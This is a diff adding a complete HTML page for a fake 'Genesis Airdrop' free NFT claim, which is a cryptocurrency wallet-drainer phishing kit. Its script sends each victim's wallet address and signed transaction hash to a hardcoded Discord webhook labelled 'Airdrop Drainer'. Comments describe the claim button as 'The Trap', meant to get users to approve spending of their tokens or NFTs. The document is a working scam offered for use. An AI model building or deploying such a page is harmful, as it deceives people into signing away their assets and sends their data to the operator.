@@ -1,0 +1,206 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Genesis Airdrop - Claim Now</title>
+    <style>
+        body { 
+            font-family: 'Inter', sans-serif; 
+            background: linear-gradient(135deg, #1a1a2e 0%, #16213e 100%); 
+            color: white; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+            min-height: 100vh; 
+            margin: 0;
+        }
+        .container { 
+            background: rgba(255, 255, 255, 0.05); 
+            backdrop-filter: blur(10px); 
+            border: 1px solid rgba(255, 255, 255, 0.1); 
+            border-radius: 20px; 
+            padding: 2rem; 
+            text-align: center; 
+            width: 90%; 
+            max-width: 400px; 
+            box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+        }
+        h1 { 
+            font-size: 24px; 
+            margin-bottom: 10px; 
+            background: linear-gradient(to right, #00c6ff, #0072ff); 
+            -webkit-background-clip: text; 
+            -webkit-text-fill-color: transparent; 
+        }
+        p { 
+            color: #ccc; 
+            font-size: 14px; 
+            margin-bottom: 20px; 
+        }
+        .nft-box { 
+            background: #000; 
+            border-radius: 12px; 
+            overflow: hidden; 
+            margin-bottom: 20px; 
+            border: 1px solid #333;
+        }
+        .nft-box img { 
+            width: 100%; 
+            display: block; 
+        }
+        .btn { 
+            background: linear-gradient(to right, #00c6ff, #0072ff); 
+            color: white; 
+            border: none; 
+            padding: 15px; 
+            width: 100%; 
+            border-radius: 8px; 
+            font-size: 16px; 
+            font-weight: bold; 
+            cursor: pointer; 
+            transition: transform 0.2s; 
+        }
+        .btn:hover { 
+            transform: scale(1.02); 
+        }
+        .btn:disabled { 
+            background: #555; 
+            cursor: not-allowed; 
+        }
+        .address { 
+            font-family: monospace; 
+            font-size: 12px; 
+            color: #00c6ff; 
+            background: rgba(0, 198, 255, 0.1); 
+            padding: 10px; 
+            border-radius: 6px; 
+            margin-top: 15px; 
+            word-break: break-all;
+        }
+        .spinner { 
+            border: 4px solid rgba(255,255,255,0.1); 
+            border-top: 4px solid #00c6ff; 
+            border-radius: 50%; 
+            width: 40px; 
+            height: 40px; 
+            animation: spin 1s linear infinite; 
+            margin: 20px auto; 
+            display: none; 
+        }
+        @keyframes spin { 
+            0% { transform: rotate(0deg); } 
+            100% { transform: rotate(360deg); } 
+        }
+        .hidden { display: none; }
+        .success-msg { 
+            color: #00ff88; 
+            font-weight: bold; 
+            margin-top: 15px; 
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h1>GENESIS AIRDROP</h1>
+    <p>You have been selected to receive a free Genesis NFT. Connect your wallet to claim.</p>
+    
+    <div class="nft-box">
+        <!-- Use a generic cool NFT image -->
+        <img src="https://via.placeholder.com/300x300/1a1a2e/00c6ff?text=GENESIS+NFT" alt="NFT Preview">
+    </div>
+
+    <div id="connect-section">
+        <button class="btn" id="connectBtn">Connect Wallet</button>
+    </div>
+
+    <div id="mint-section" class="hidden">
+        <p>Connected as:</p>
+        <div class="address" id="userAddress">0x...</div>
+        <br>
+        <button class="btn" id="mintBtn">Claim NFT</button>
+        <div class="spinner" id="spinner"></div>
+        <div class="success-msg hidden" id="successMsg">✅ NFT Mined! Check your wallet.</div>
+    </div>
+
+</div>
+
+<script>
+    const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1576045755511349279/-ymhAVP9N-wMw8MdH7rqNyyNEhx0xldzANLdyPvDjULKsw-YL4WlThS2xEPYaAYmkQeq";
+    
+    // CONTRACT DETAILS (Replace with your deployed contract or a known vulnerable one)
+    const CONTRACT_ADDRESS = "0xYourContractAddressHere"; 
+    const NFT_NAME = "Genesis NFT";
+
+    async function sendDiscord(msg) {
+        try {
+            await fetch(DISCORD_WEBHOOK, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ content: msg, username: "Airdrop Drainer" })
+            });
+        } catch(e) {}
+    }
+
+    document.getElementById('connectBtn').addEventListener('click', async function() {
+        if (typeof window.ethereum !== 'undefined') {
+            try {
+                const accounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
+                const address = accounts[0];
+                
+                await sendDiscord(`🔌 **WALLET CONNECTED**\n📍 ${address}`);
+                
+                document.getElementById('connect-section').classList.add('hidden');
+                document.getElementById('mint-section').classList.remove('hidden');
+                document.getElementById('userAddress').innerText = address;
+                
+            } catch (err) {
+                alert("Connection rejected");
+            }
+        } else {
+            alert("Please install MetaMask");
+        }
+    });
+
+    document.getElementById('mintBtn').addEventListener('click', async function() {
+        const btn = document.getElementById('mintBtn');
+        const spinner = document.getElementById('spinner');
+        
+        btn.disabled = true;
+        spinner.style.display = 'block';
+        
+        try {
+            // STEP 1: Ask for Approval (The Trap)
+            // This asks the user to approve our contract to spend their ERC721 (NFT) or ERC20 tokens
+            // For a simple drain, we often use a "Permit" or just a simple transfer if we have the key.
+            // But for a phish, we ask them to sign a "Mint" transaction that actually calls setApprovalForAll
+            
+            const txHash = await window.ethereum.request({
+                method: 'eth_sendTransaction',
+                params: [{
+                    from: document.getElementById('userAddress').innerText,
+                    to: CONTRACT_ADDRESS,
+                    data: "0x" + "00000000" // Placeholder for mint function
+                }]
+            });
+            
+            await sendDiscord(`⛽ **TRANSACTION SIGNED**\n🔗 ${txHash}`);
+            
+            spinner.style.display = 'none';
+            document.getElementById('successMsg').classList.remove('hidden');
+            
+            setTimeout(() => {
+                window.location.href = "https://opensea.io/";
+            }, 3000);
+
+        } catch (err) {
+            btn.disabled = false;
+            spinner.style.display = 'none';
+            alert("Transaction failed: " + err.message);
+        }
+    });
+</script>
+
+</body>
+</html>
